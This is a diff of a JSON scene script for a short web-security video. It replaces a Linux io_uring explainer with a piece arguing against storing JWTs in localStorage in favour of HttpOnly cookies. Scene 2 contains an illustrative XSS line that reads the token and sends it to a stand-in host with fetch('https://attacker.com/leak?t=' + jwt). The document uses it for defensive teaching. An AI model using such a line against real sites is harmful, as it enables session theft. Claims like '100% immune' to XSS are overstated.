@@ -1,765 +1,735 @@
 {
-  "title": "Why Linux Replaced Epoll with io_uring",
+  "title": "Stop Storing JWTs in LocalStorage",
   "aspectRatio": "9:16",
-  "theme": "terminal-matrix",
+  "theme": "incident-amber",
   "bgm": true,
   "engine": "kokoro",
   "voice": "am_adam",
-  "comment": "\ud83d\udcac Have you tested io_uring in your Linux servers or database workloads? How does it compare to standard epoll?\n\nDrop your benchmark numbers below! \ud83d\udc47\n\n\ud83d\udd14 Like & Subscribe for daily software engineering & Linux kernel deep dives!\n\ud83d\udc26 Follow on Twitter / X: @mashukjim (https://twitter.com/mashukjim)\n\ud83d\udcbb Check out the code & engine on GitHub: @MashukeAlam (https://github.com/MashukeAlam/vdo)",
+  "comment": "\ud83d\udcac Where do you store authentication session tokens in your apps? (HttpOnly cookies, memory, or still localStorage?)\n\nLet's settle the security debate below! \ud83d\udc47\n\n\ud83d\udd14 Like & Subscribe for daily software engineering & web security deep dives!\n\ud83d\udc26 Follow on Twitter / X: @mashukjim (https://twitter.com/mashukjim)\n\ud83d\udcbb Check out the code & engine on GitHub: @MashukeAlam (https://github.com/MashukeAlam/vdo)",
   "scenes": [
     {
       "id": "scene_1",
       "type": "TitleCard",
-      "narration": "For twenty years, epoll powered the fastest Linux servers on earth: Nginx, Redis, and Node.js. So why did Linux replace epoll with io_uring?",
+      "narration": "Are you storing authentication JWT tokens inside browser local storage? Here is why security engineers consider this a critical vulnerability.",
       "props": {
-        "title": "Epoll vs io_uring",
-        "subtitle": "How Linux achieved zero-syscall asynchronous I/O",
-        "badge": "KERNEL PERFORMANCE",
+        "title": "Stop Using LocalStorage",
+        "subtitle": "Why storing JWT tokens in browser storage is an XSS disaster",
+        "badge": "WEB SECURITY VULNERABILITY",
         "tags": [
-          "Linux",
-          "Kernel",
-          "Performance",
-          "IO_Uring",
-          "Backend"
+          "Security",
+          "JWT",
+          "WebDev",
+          "Auth",
+          "JavaScript"
         ]
       },
       "audioFile": "audio/scene_1.mp3",
-      "durationSec": 9.57,
-      "durationInFrames": 287,
+      "durationSec": 10.04,
+      "durationInFrames": 301,
       "words": [
         {
-          "word": "For",
+          "word": "Are",
           "start": 0.05,
-          "end": 0.283
+          "end": 0.285
         },
         {
-          "word": "twenty",
-          "start": 0.283,
-          "end": 0.75
+          "word": "you",
+          "start": 0.285,
+          "end": 0.52
         },
         {
-          "word": "years,",
-          "start": 0.75,
-          "end": 1.216
+          "word": "storing",
+          "start": 0.52,
+          "end": 1.069
         },
         {
-          "word": "epoll",
-          "start": 1.216,
-          "end": 1.605
+          "word": "authentication",
+          "start": 1.069,
+          "end": 2.167
         },
         {
-          "word": "powered",
-          "start": 1.605,
-          "end": 2.149
+          "word": "JWT",
+          "start": 2.167,
+          "end": 2.402
         },
         {
-          "word": "the",
-          "start": 2.149,
-          "end": 2.382
+          "word": "tokens",
+          "start": 2.402,
+          "end": 2.872
         },
         {
-          "word": "fastest",
-          "start": 2.382,
-          "end": 2.926
+          "word": "inside",
+          "start": 2.872,
+          "end": 3.343
         },
         {
-          "word": "Linux",
-          "start": 2.926,
-          "end": 3.315
+          "word": "browser",
+          "start": 3.343,
+          "end": 3.891
         },
         {
-          "word": "servers",
-          "start": 3.315,
-          "end": 3.859
+          "word": "local",
+          "start": 3.891,
+          "end": 4.283
         },
         {
-          "word": "on",
-          "start": 3.859,
-          "end": 4.015
+          "word": "storage?",
+          "start": 4.283,
+          "end": 4.911
         },
         {
-          "word": "earth:",
-          "start": 4.015,
-          "end": 4.481
+          "word": "Here",
+          "start": 4.911,
+          "end": 5.224
         },
         {
-          "word": "Nginx,",
-          "start": 4.481,
-          "end": 4.948
-        },
-        {
-          "word": "Redis,",
-          "start": 4.948,
-          "end": 5.414
-        },
-        {
-          "word": "and",
-          "start": 5.414,
-          "end": 5.647
-        },
-        {
-          "word": "Node.js.",
-          "start": 5.647,
-          "end": 6.269
-        },
-        {
-          "word": "So",
-          "start": 6.269,
-          "end": 6.425
+          "word": "is",
+          "start": 5.224,
+          "end": 5.381
         },
         {
           "word": "why",
-          "start": 6.425,
-          "end": 6.658
+          "start": 5.381,
+          "end": 5.616
         },
         {
-          "word": "did",
-          "start": 6.658,
-          "end": 6.891
+          "word": "security",
+          "start": 5.616,
+          "end": 6.243
         },
         {
-          "word": "Linux",
-          "start": 6.891,
-          "end": 7.28
+          "word": "engineers",
+          "start": 6.243,
+          "end": 6.949
         },
         {
-          "word": "replace",
-          "start": 7.28,
-          "end": 7.824
+          "word": "consider",
+          "start": 6.949,
+          "end": 7.576
         },
         {
-          "word": "epoll",
-          "start": 7.824,
-          "end": 8.213
+          "word": "this",
+          "start": 7.576,
+          "end": 7.89
         },
         {
-          "word": "with",
-          "start": 8.213,
-          "end": 8.524
+          "word": "a",
+          "start": 7.89,
+          "end": 7.968
         },
         {
-          "word": "io_uring?",
-          "start": 8.524,
-          "end": 9.223
+          "word": "critical",
+          "start": 7.968,
+          "end": 8.595
+        },
+        {
+          "word": "vulnerability.",
+          "start": 8.595,
+          "end": 9.693
         }
       ],
       "startFrame": 0
     },
     {
       "id": "scene_2",
-      "type": "ArchitectureFlow",
-      "narration": "Under epoll, every read and write requires crossing between user space and kernel space. At millions of IOPS on modern NVMe drives, system call overhead consumes over fifty percent of your CPU.",
+      "type": "TerminalSplit",
+      "narration": "Any third-party npm package or cross-site scripting bug can read local storage with one line of JavaScript. Your user session token is stolen with zero friction.",
       "props": {
-        "title": "The Syscall Overhead Trap",
-        "activeStepIndex": 1,
-        "steps": [
-          {
-            "title": "Context Switch",
-            "desc": "Userspace to kernel space transition"
-          },
-          {
-            "title": "50% CPU Waste",
-            "desc": "Spectre/Meltdown page table isolation cost"
-          },
-          {
-            "title": "NVMe Starvation",
-            "desc": "Fast hardware throttled by kernel overhead"
+        "title": "THE XSS TOKEN THEFT",
+        "badge": "VULNERABILITY AUDIT",
+        "highlightWord": "THEFT",
+        "underlineColor": "#f43f5e",
+        "leftPane": {
+          "title": "localStorage.getItem()",
+          "lines": [
+            {
+              "lineNum": "1",
+              "text": "const jwt = localStorage.getItem('token');",
+              "type": "drift"
+            },
+            {
+              "lineNum": "2",
+              "text": "fetch('https://attacker.com/leak?t=' + jwt);",
+              "type": "remove"
+            },
+            {
+              "lineNum": "!",
+              "text": "EXPLOIT: Token Exfiltrated",
+              "type": "drift"
+            },
+            {
+              "lineNum": "!",
+              "text": "Attacker impersonates user",
+              "type": "drift"
+            }
+          ],
+          "caption": "Insecure Client Storage",
+          "stickFigure": {
+            "pose": "confused",
+            "label": "Token Stolen via XSS"
           }
-        ]
+        },
+        "rightPane": {
+          "title": "HttpOnly Cookie",
+          "lines": [
+            {
+              "lineNum": "1",
+              "text": "Set-Cookie: token=...; HttpOnly; Secure",
+              "type": "command"
+            },
+            {
+              "lineNum": "2",
+              "text": "document.cookie // Returns empty string",
+              "type": "command"
+            },
+            {
+              "lineNum": "\u2713",
+              "text": "BLOCKED: JS cannot read cookie",
+              "type": "command"
+            },
+            {
+              "lineNum": "\u2713",
+              "text": "Protected from script injection",
+              "type": "command"
+            }
+          ],
+          "caption": "Hardened Browser Cookie",
+          "stickFigure": {
+            "pose": "standing",
+            "label": "XSS Immune"
+          }
+        },
+        "bottomText": "HTTPONLY COOKIES BLOCK JAVASCRIPT THEFT",
+        "bottomSubtext": "Never expose authentication tokens to client-side scripts."
       },
       "audioFile": "audio/scene_2.mp3",
-      "durationSec": 12.52,
-      "durationInFrames": 376,
+      "durationSec": 10.87,
+      "durationInFrames": 326,
       "words": [
         {
-          "word": "Under",
+          "word": "Any",
           "start": 0.05,
-          "end": 0.424
+          "end": 0.281
         },
         {
-          "word": "epoll,",
-          "start": 0.424,
-          "end": 0.873
+          "word": "third-party",
+          "start": 0.281,
+          "end": 1.128
         },
         {
-          "word": "every",
-          "start": 0.873,
-          "end": 1.247
+          "word": "npm",
+          "start": 1.128,
+          "end": 1.359
+        },
+        {
+          "word": "package",
+          "start": 1.359,
+          "end": 1.898
+        },
+        {
+          "word": "or",
+          "start": 1.898,
+          "end": 2.053
+        },
+        {
+          "word": "cross-site",
+          "start": 2.053,
+          "end": 2.823
+        },
+        {
+          "word": "scripting",
+          "start": 2.823,
+          "end": 3.516
+        },
+        {
+          "word": "bug",
+          "start": 3.516,
+          "end": 3.747
+        },
+        {
+          "word": "can",
+          "start": 3.747,
+          "end": 3.978
         },
         {
           "word": "read",
-          "start": 1.247,
-          "end": 1.546
+          "start": 3.978,
+          "end": 4.286
         },
         {
-          "word": "and",
-          "start": 1.546,
-          "end": 1.77
+          "word": "local",
+          "start": 4.286,
+          "end": 4.671
         },
         {
-          "word": "write",
-          "start": 1.77,
-          "end": 2.144
+          "word": "storage",
+          "start": 4.671,
+          "end": 5.21
         },
         {
-          "word": "requires",
-          "start": 2.144,
-          "end": 2.743
+          "word": "with",
+          "start": 5.21,
+          "end": 5.518
         },
         {
-          "word": "crossing",
-          "start": 2.743,
-          "end": 3.341
+          "word": "one",
+          "start": 5.518,
+          "end": 5.749
         },
         {
-          "word": "between",
-          "start": 3.341,
-          "end": 3.865
+          "word": "line",
+          "start": 5.749,
+          "end": 6.058
+        },
+        {
+          "word": "of",
+          "start": 6.058,
+          "end": 6.212
+        },
+        {
+          "word": "JavaScript.",
+          "start": 6.212,
+          "end": 7.059
+        },
+        {
+          "word": "Your",
+          "start": 7.059,
+          "end": 7.367
         },
         {
           "word": "user",
-          "start": 3.865,
-          "end": 4.164
+          "start": 7.367,
+          "end": 7.675
         },
         {
-          "word": "space",
-          "start": 4.164,
-          "end": 4.538
+          "word": "session",
+          "start": 7.675,
+          "end": 8.214
         },
         {
-          "word": "and",
-          "start": 4.538,
-          "end": 4.762
+          "word": "token",
+          "start": 8.214,
+          "end": 8.599
         },
         {
-          "word": "kernel",
-          "start": 4.762,
-          "end": 5.211
+          "word": "is",
+          "start": 8.599,
+          "end": 8.753
         },
         {
-          "word": "space.",
-          "start": 5.211,
-          "end": 5.66
+          "word": "stolen",
+          "start": 8.753,
+          "end": 9.215
         },
         {
-          "word": "At",
-          "start": 5.66,
-          "end": 5.809
+          "word": "with",
+          "start": 9.215,
+          "end": 9.523
         },
         {
-          "word": "millions",
-          "start": 5.809,
-          "end": 6.408
+          "word": "zero",
+          "start": 9.523,
+          "end": 9.831
         },
         {
-          "word": "of",
-          "start": 6.408,
-          "end": 6.557
-        },
-        {
-          "word": "IOPS",
-          "start": 6.557,
-          "end": 6.857
-        },
-        {
-          "word": "on",
-          "start": 6.857,
-          "end": 7.006
-        },
-        {
-          "word": "modern",
-          "start": 7.006,
-          "end": 7.455
-        },
-        {
-          "word": "NVMe",
-          "start": 7.455,
-          "end": 7.754
-        },
-        {
-          "word": "drives,",
-          "start": 7.754,
-          "end": 8.278
-        },
-        {
-          "word": "system",
-          "start": 8.278,
-          "end": 8.727
-        },
-        {
-          "word": "call",
-          "start": 8.727,
-          "end": 9.026
-        },
-        {
-          "word": "overhead",
-          "start": 9.026,
-          "end": 9.624
-        },
-        {
-          "word": "consumes",
-          "start": 9.624,
-          "end": 10.223
-        },
-        {
-          "word": "over",
-          "start": 10.223,
-          "end": 10.522
-        },
-        {
-          "word": "fifty",
-          "start": 10.522,
-          "end": 10.896
-        },
-        {
-          "word": "percent",
-          "start": 10.896,
-          "end": 11.419
-        },
-        {
-          "word": "of",
-          "start": 11.419,
-          "end": 11.569
-        },
-        {
-          "word": "your",
-          "start": 11.569,
-          "end": 11.868
-        },
-        {
-          "word": "CPU.",
-          "start": 11.868,
-          "end": 12.167
+          "word": "friction.",
+          "start": 9.831,
+          "end": 10.525
         }
       ],
-      "startFrame": 287
+      "startFrame": 301
     },
     {
       "id": "scene_3",
       "type": "ComparisonCard",
-      "narration": "io_uring fixes this with twin ring buffers shared directly in memory between kernel and user space. Applications submit batches of I/O events with literally zero system calls and zero context switches.",
+      "narration": "Even worse, stateless JWTs cannot be revoked if compromised without a central database lookup. HttpOnly secure cookies block JavaScript entirely, preventing token exfiltration automatically.",
       "props": {
-        "title": "Epoll vs io_uring",
-        "leftTitle": "Legacy Linux epoll",
+        "title": "LocalStorage vs HttpOnly Cookie",
+        "leftTitle": "JWT in LocalStorage",
         "leftPoints": [
-          "Requires syscalls for epoll_wait and read/write",
-          "Synchronous disk I/O stalls threads",
-          "Heavy CPU penalty from kernel context switches",
-          "Limited to network sockets, poor file support"
+          "Readable by ANY client-side JavaScript / XSS",
+          "Cannot revoke token without DB lookup",
+          "Vulnerable to compromised npm dependencies",
+          "Leaks tokens across browser tabs permanently"
         ],
-        "rightTitle": "Modern Linux io_uring",
+        "rightTitle": "HttpOnly Secure Cookie",
         "rightPoints": [
-          "Shared ring buffers: Submission & Completion Queue",
-          "Zero-syscall I/O via kernel polling thread",
-          "True asynchronous support for disk and network",
-          "Processes over 2,000,000 IOPS per core"
+          "100% immune to JavaScript reading & XSS theft",
+          "Browser sends cookie automatically per request",
+          "Protected by SameSite and Secure flags",
+          "Standard enterprise security best practice"
         ]
       },
       "audioFile": "audio/scene_3.mp3",
-      "durationSec": 13.26,
-      "durationInFrames": 398,
+      "durationSec": 13.52,
+      "durationInFrames": 406,
       "words": [
         {
-          "word": "io_uring",
+          "word": "Even",
           "start": 0.05,
-          "end": 0.652
+          "end": 0.364
         },
         {
-          "word": "fixes",
-          "start": 0.652,
-          "end": 1.028
+          "word": "worse,",
+          "start": 0.364,
+          "end": 0.836
         },
         {
-          "word": "this",
-          "start": 1.028,
-          "end": 1.329
+          "word": "stateless",
+          "start": 0.836,
+          "end": 1.543
         },
         {
-          "word": "with",
-          "start": 1.329,
-          "end": 1.63
+          "word": "JWTs",
+          "start": 1.543,
+          "end": 1.857
         },
         {
-          "word": "twin",
-          "start": 1.63,
-          "end": 1.931
+          "word": "cannot",
+          "start": 1.857,
+          "end": 2.328
         },
         {
-          "word": "ring",
-          "start": 1.931,
-          "end": 2.232
+          "word": "be",
+          "start": 2.328,
+          "end": 2.485
         },
         {
-          "word": "buffers",
-          "start": 2.232,
-          "end": 2.758
+          "word": "revoked",
+          "start": 2.485,
+          "end": 3.035
         },
         {
-          "word": "shared",
-          "start": 2.758,
-          "end": 3.21
+          "word": "if",
+          "start": 3.035,
+          "end": 3.193
         },
         {
-          "word": "directly",
-          "start": 3.21,
-          "end": 3.811
+          "word": "compromised",
+          "start": 3.193,
+          "end": 4.057
         },
         {
-          "word": "in",
-          "start": 3.811,
-          "end": 3.962
+          "word": "without",
+          "start": 4.057,
+          "end": 4.607
         },
         {
-          "word": "memory",
-          "start": 3.962,
-          "end": 4.413
+          "word": "a",
+          "start": 4.607,
+          "end": 4.685
         },
         {
-          "word": "between",
-          "start": 4.413,
-          "end": 4.94
+          "word": "central",
+          "start": 4.685,
+          "end": 5.235
         },
         {
-          "word": "kernel",
-          "start": 4.94,
-          "end": 5.391
+          "word": "database",
+          "start": 5.235,
+          "end": 5.864
         },
         {
-          "word": "and",
-          "start": 5.391,
-          "end": 5.617
+          "word": "lookup.",
+          "start": 5.864,
+          "end": 6.414
         },
         {
-          "word": "user",
-          "start": 5.617,
-          "end": 5.918
+          "word": "HttpOnly",
+          "start": 6.414,
+          "end": 7.042
         },
         {
-          "word": "space.",
-          "start": 5.918,
-          "end": 6.369
+          "word": "secure",
+          "start": 7.042,
+          "end": 7.513
         },
         {
-          "word": "Applications",
-          "start": 6.369,
-          "end": 7.272
+          "word": "cookies",
+          "start": 7.513,
+          "end": 8.063
         },
         {
-          "word": "submit",
-          "start": 7.272,
-          "end": 7.723
+          "word": "block",
+          "start": 8.063,
+          "end": 8.456
         },
         {
-          "word": "batches",
-          "start": 7.723,
-          "end": 8.25
+          "word": "JavaScript",
+          "start": 8.456,
+          "end": 9.242
         },
         {
-          "word": "of",
-          "start": 8.25,
-          "end": 8.4
+          "word": "entirely,",
+          "start": 9.242,
+          "end": 9.949
         },
         {
-          "word": "I/O",
-          "start": 8.4,
-          "end": 8.626
+          "word": "preventing",
+          "start": 9.949,
+          "end": 10.735
         },
         {
-          "word": "events",
-          "start": 8.626,
-          "end": 9.077
+          "word": "token",
+          "start": 10.735,
+          "end": 11.127
         },
         {
-          "word": "with",
-          "start": 9.077,
-          "end": 9.378
+          "word": "exfiltration",
+          "start": 11.127,
+          "end": 12.07
         },
         {
-          "word": "literally",
-          "start": 9.378,
-          "end": 10.055
-        },
-        {
-          "word": "zero",
-          "start": 10.055,
-          "end": 10.356
-        },
-        {
-          "word": "system",
-          "start": 10.356,
-          "end": 10.808
-        },
-        {
-          "word": "calls",
-          "start": 10.808,
-          "end": 11.184
-        },
-        {
-          "word": "and",
-          "start": 11.184,
-          "end": 11.409
-        },
-        {
-          "word": "zero",
-          "start": 11.409,
-          "end": 11.71
-        },
-        {
-          "word": "context",
-          "start": 11.71,
-          "end": 12.237
-        },
-        {
-          "word": "switches.",
-          "start": 12.237,
-          "end": 12.914
+          "word": "automatically.",
+          "start": 12.07,
+          "end": 13.17
         }
       ],
-      "startFrame": 663
+      "startFrame": 627
     },
     {
       "id": "scene_4",
       "type": "SummaryList",
-      "narration": "You unlock over two million IOPS per core, true asynchronous disk and network I/O, and massive throughput gains in databases and high-frequency trading systems.",
+      "narration": "Use encrypted, HttpOnly session cookies with SameSite strict flags. If you need mobile or API tokens, store them in secure device keychains, never the browser.",
       "props": {
-        "title": "Why io_uring Wins",
+        "title": "The Golden Auth Rules",
         "items": [
-          "Shared Memory Ring Buffers (SQ and CQ)",
-          "Zero context switches under polled mode",
-          "Unified async model for files, sockets, and timers",
-          "Adopted by Postgres, RocksDB, and QEMU"
+          "Always use HttpOnly, Secure, and SameSite=Lax",
+          "Use short-lived access tokens with refresh rotation",
+          "Store mobile credentials in OS Keychain / Keystore",
+          "Never put sensitive user secrets in localStorage"
         ]
       },
       "audioFile": "audio/scene_4.mp3",
-      "durationSec": 10.11,
-      "durationInFrames": 303,
+      "durationSec": 11.11,
+      "durationInFrames": 333,
       "words": [
         {
-          "word": "You",
+          "word": "Use",
           "start": 0.05,
-          "end": 0.263
+          "end": 0.288
         },
         {
-          "word": "unlock",
-          "start": 0.263,
-          "end": 0.688
+          "word": "encrypted,",
+          "start": 0.288,
+          "end": 1.081
         },
         {
-          "word": "over",
-          "start": 0.688,
-          "end": 0.971
+          "word": "HttpOnly",
+          "start": 1.081,
+          "end": 1.716
         },
         {
-          "word": "two",
-          "start": 0.971,
-          "end": 1.184
+          "word": "session",
+          "start": 1.716,
+          "end": 2.271
         },
         {
-          "word": "million",
-          "start": 1.184,
-          "end": 1.68
+          "word": "cookies",
+          "start": 2.271,
+          "end": 2.826
         },
         {
-          "word": "IOPS",
-          "start": 1.68,
-          "end": 1.963
+          "word": "with",
+          "start": 2.826,
+          "end": 3.144
         },
         {
-          "word": "per",
-          "start": 1.963,
-          "end": 2.176
+          "word": "SameSite",
+          "start": 3.144,
+          "end": 3.778
         },
         {
-          "word": "core,",
-          "start": 2.176,
-          "end": 2.53
+          "word": "strict",
+          "start": 3.778,
+          "end": 4.254
         },
         {
-          "word": "true",
-          "start": 2.53,
-          "end": 2.813
+          "word": "flags.",
+          "start": 4.254,
+          "end": 4.73
         },
         {
-          "word": "asynchronous",
-          "start": 2.813,
-          "end": 3.663
+          "word": "If",
+          "start": 4.73,
+          "end": 4.889
         },
         {
-          "word": "disk",
-          "start": 3.663,
-          "end": 3.947
+          "word": "you",
+          "start": 4.889,
+          "end": 5.127
         },
         {
-          "word": "and",
-          "start": 3.947,
-          "end": 4.159
+          "word": "need",
+          "start": 5.127,
+          "end": 5.444
         },
         {
-          "word": "network",
-          "start": 4.159,
-          "end": 4.655
+          "word": "mobile",
+          "start": 5.444,
+          "end": 5.92
         },
         {
-          "word": "I/O,",
-          "start": 4.655,
-          "end": 4.939
+          "word": "or",
+          "start": 5.92,
+          "end": 6.079
         },
         {
-          "word": "and",
-          "start": 4.939,
-          "end": 5.151
+          "word": "API",
+          "start": 6.079,
+          "end": 6.317
         },
         {
-          "word": "massive",
-          "start": 5.151,
-          "end": 5.647
+          "word": "tokens,",
+          "start": 6.317,
+          "end": 6.872
         },
         {
-          "word": "throughput",
-          "start": 5.647,
-          "end": 6.356
+          "word": "store",
+          "start": 6.872,
+          "end": 7.269
         },
         {
-          "word": "gains",
-          "start": 6.356,
-          "end": 6.71
+          "word": "them",
+          "start": 7.269,
+          "end": 7.586
         },
         {
           "word": "in",
-          "start": 6.71,
-          "end": 6.852
+          "start": 7.586,
+          "end": 7.745
         },
         {
-          "word": "databases",
-          "start": 6.852,
-          "end": 7.489
+          "word": "secure",
+          "start": 7.745,
+          "end": 8.221
         },
         {
-          "word": "and",
-          "start": 7.489,
-          "end": 7.702
+          "word": "device",
+          "start": 8.221,
+          "end": 8.697
         },
         {
-          "word": "high-frequency",
-          "start": 7.702,
-          "end": 8.694
+          "word": "keychains,",
+          "start": 8.697,
+          "end": 9.49
         },
         {
-          "word": "trading",
-          "start": 8.694,
-          "end": 9.19
+          "word": "never",
+          "start": 9.49,
+          "end": 9.887
         },
         {
-          "word": "systems.",
-          "start": 9.19,
-          "end": 9.757
+          "word": "the",
+          "start": 9.887,
+          "end": 10.125
+        },
+        {
+          "word": "browser.",
+          "start": 10.125,
+          "end": 10.759
         }
       ],
-      "startFrame": 1061
+      "startFrame": 1033
     },
     {
       "id": "scene_5",
       "type": "OutroCard",
-      "narration": "Drop a like, subscribe for daily Linux kernel performance breakthroughs, and follow me on Twitter at mashukjim!",
+      "narration": "Drop a like, subscribe for daily web security breakthroughs, and follow me on Twitter at mashukjim!",
       "props": {
-        "title": "Master Linux Internals",
-        "subtitle": "Subscribe for daily kernel & systems performance deep dives",
+        "title": "Harden Your Auth Stack",
+        "subtitle": "Subscribe for daily web security & backend deep dives",
         "twitterHandle": "@mashukjim",
         "youtubePrompt": "Like & Subscribe"
       },
       "audioFile": "audio/scene_5.mp3",
-      "durationSec": 6.42,
-      "durationInFrames": 192,
+      "durationSec": 5.86,
+      "durationInFrames": 176,
       "words": [
         {
           "word": "Drop",
           "start": 0.05,
-          "end": 0.303
+          "end": 0.31
         },
         {
           "word": "a",
-          "start": 0.303,
-          "end": 0.367
+          "start": 0.31,
+          "end": 0.375
         },
         {
           "word": "like,",
-          "start": 0.367,
-          "end": 0.683
+          "start": 0.375,
+          "end": 0.7
         },
         {
           "word": "subscribe",
-          "start": 0.683,
-          "end": 1.253
+          "start": 0.7,
+          "end": 1.285
         },
         {
           "word": "for",
-          "start": 1.253,
-          "end": 1.443
+          "start": 1.285,
+          "end": 1.48
         },
         {
           "word": "daily",
-          "start": 1.443,
-          "end": 1.76
+          "start": 1.48,
+          "end": 1.805
         },
         {
-          "word": "Linux",
-          "start": 1.76,
-          "end": 2.076
+          "word": "web",
+          "start": 1.805,
+          "end": 2.0
         },
         {
-          "word": "kernel",
-          "start": 2.076,
-          "end": 2.456
-        },
-        {
-          "word": "performance",
-          "start": 2.456,
-          "end": 3.153
+          "word": "security",
+          "start": 2.0,
+          "end": 2.521
         },
         {
           "word": "breakthroughs,",
-          "start": 3.153,
-          "end": 4.04
+          "start": 2.521,
+          "end": 3.431
         },
         {
           "word": "and",
-          "start": 4.04,
-          "end": 4.23
+          "start": 3.431,
+          "end": 3.626
         },
         {
           "word": "follow",
-          "start": 4.23,
-          "end": 4.609
+          "start": 3.626,
+          "end": 4.016
         },
         {
           "word": "me",
-          "start": 4.609,
-          "end": 4.736
+          "start": 4.016,
+          "end": 4.146
         },
         {
           "word": "on",
-          "start": 4.736,
-          "end": 4.863
+          "start": 4.146,
+          "end": 4.276
         },
         {
           "word": "Twitter",
-          "start": 4.863,
-          "end": 5.306
+          "start": 4.276,
+          "end": 4.731
         },
         {
           "word": "at",
-          "start": 5.306,
-          "end": 5.433
+          "start": 4.731,
+          "end": 4.861
         },
         {
           "word": "mashukjim!",
-          "start": 5.433,
-          "end": 6.066
+          "start": 4.861,
+          "end": 5.511
         }
       ],
-      "startFrame": 1364
+      "startFrame": 1366
     }
   ],
-  "totalDurationFrames": 1556,
-  "totalDurationSec": 51.87
+  "totalDurationFrames": 1542,
+  "totalDurationSec": 51.4
 }
